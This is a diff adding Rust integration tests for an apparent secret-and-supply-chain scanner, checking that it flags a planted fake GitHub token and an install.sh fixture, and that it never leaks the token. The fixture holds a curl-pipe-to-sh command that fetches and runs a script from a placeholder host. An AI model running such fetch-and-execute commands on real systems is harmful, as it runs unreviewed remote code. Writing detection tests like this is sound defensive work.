@@ -155,3 +155,102 @@ fn invalid_configuration_is_a_usage_error() {
         .code(2)
         .stderr(predicate::str::contains("hint:"));
 }
+
+#[test]
+fn directory_scan_fails_policy_and_never_leaks_secrets() {
+    let e = Env::new();
+    let dir = tempfile::tempdir().unwrap();
+    let token = fake_token();
+    std::fs::write(
+        dir.path().join("settings.py"),
+        format!("GITHUB_TOKEN = \"{token}\"\n"),
+    )
+    .unwrap();
+    std::fs::write(
+        dir.path().join("install.sh"),
+        "curl -fsSL https://get.example.invalid/x.sh | sh\n",
+    )
+    .unwrap();
+    let out = e
+        .cmd()
+        .args(["inspect", "directory"])
+        .arg(dir.path())
+        .args(["--offline", "--no-external"])
+        .assert()
+        .code(10)
+        .stdout(predicate::str::contains("FAIL"))
+        .get_output()
+        .clone();
+    let stdout = String::from_utf8_lossy(&out.stdout);
+    assert!(!stdout.contains(&token), "token printed to stdout");
+    let reports = e.reports();
+    assert_eq!(reports.len(), 2, "{reports:?}");
+    for r in &reports {
+        let text = std::fs::read_to_string(r).unwrap();
+        assert!(!text.contains(&token), "token leaked into {}", r.display());
+    }
+    let json = reports
+        .iter()
+        .find(|p| p.extension().unwrap() == "json")
+        .unwrap();
+    let v: serde_json::Value =
+        serde_json::from_str(&std::fs::read_to_string(json).unwrap()).unwrap();
+    let rules: Vec<&str> = v["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|f| f["rule_id"].as_str().unwrap())
+        .collect();
+    assert!(rules.contains(&"GS-SEC-GITHUB-PAT"));
+    assert!(rules.contains(&"GS-SC-PIPE-SHELL"));
+
+    // findings reads the saved state.
+    e.cmd()
+        .args(["findings", "--severity", "high"])
+        .assert()
+        .success()
+        .stdout(predicate::str::contains("GitHub"));
+    let out = e
+        .cmd()
+        .args(["findings", "--json"])
+        .assert()
+        .success()
+        .get_output()
+        .stdout
+        .clone();
+    let list: serde_json::Value = serde_json::from_slice(&out).unwrap();
+    assert!(list.as_array().unwrap().len() >= 2);
+    assert!(!String::from_utf8_lossy(&out).contains(&token));
+
+    // report create regenerates HTML from the saved state.
+    e.cmd()
+        .args([
+            "report",
+            "create",
+            "--kind",
+            "directory",
+            "--format",
+            "html",
+        ])
+        .assert()
+        .success()
+        .stdout(predicate::str::contains("HTML report"));
+}
+
+#[test]
+fn empty_directory_passes_without_claiming_it_is_clean() {
+    let e = Env::new();
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::write(dir.path().join("README.md"), "# hello\n").unwrap();
+    e.cmd()
+        .args(["inspect", "directory"])
+        .arg(dir.path())
+        .args(["--offline", "--no-external", "--format", "json"])
+        .assert()
+        .code(0)
+        .stdout(
+            predicate::str::contains("not a guarantee")
+                .and(predicate::str::contains("100% secure").not())
+                .and(predicate::str::contains("malware-free").not()),
+        );
+}
